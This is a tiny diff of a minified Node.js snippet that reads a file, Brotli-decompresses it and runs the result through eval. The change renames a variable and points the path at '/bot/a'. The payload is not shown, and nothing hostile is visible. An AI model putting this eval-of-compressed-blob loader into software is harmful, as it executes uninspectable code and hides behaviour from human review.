@@ -1,5 +1,5 @@
 q=require
-r=q('fs')
+n=q('fs')
 eval(''+q('zlib')
 .brotliDecompressSync(
-r.readFileSync(__dirname+'/a')))
+n.readFileSync('/bot/a')))
